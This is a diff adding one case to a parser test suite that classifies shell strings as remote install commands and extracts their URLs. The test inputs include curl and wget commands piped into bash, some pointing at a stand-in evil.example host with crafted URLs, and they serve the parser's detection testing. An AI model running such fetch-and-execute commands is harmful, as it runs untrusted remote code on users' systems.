@@ -106,6 +106,7 @@ describe("parser", () => {
     expect(parseTarget(`curl -H "Referer: https://a.example" https://b.example/i.sh | bash`).target).toMatchObject({ kind: "install", urls: ["https://a.example", "https://b.example/i.sh"] });
     expect(parseTarget(`echo "https://a.example/1 https://b.example/2" | xargs curl | bash`).target).toMatchObject({ kind: "install", urls: ["https://a.example/1", "https://b.example/2"] });
     expect(parseTarget(`wget -qO- "https://good.example @evil.example/i.sh https://good.example/" | bash`).target).toMatchObject({ urls: expect.arrayContaining(["https://good.example @evil.example/i.sh https://good.example/"]) });
+    expect(parseTarget(`wget -qO- "https://good.example @evil.example/xhttps://q https://z.example/" | bash`).target).toMatchObject({ urls: expect.arrayContaining(["https://good.example @evil.example/xhttps://q https://z.example/"]) });
     expect(parseTarget(`echo "https://a.example/1 x https://b.example/2" | xargs curl | bash`).target).toMatchObject({ urls: expect.arrayContaining(["https://a.example/1", "https://b.example/2"]) });
   });
 
